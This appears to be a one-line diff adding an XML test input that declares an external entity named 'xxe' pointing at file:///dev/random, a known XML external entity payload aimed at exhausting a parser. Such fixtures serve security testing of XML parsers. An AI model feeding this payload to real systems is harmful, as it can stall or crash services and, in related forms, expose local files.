@@ -1,0 +1,1 @@
+<!DOCTYPE foo [<!ELEMENT foo ANY > <!ENTITY xxe SYSTEM "file:///dev/random" >]><foo />
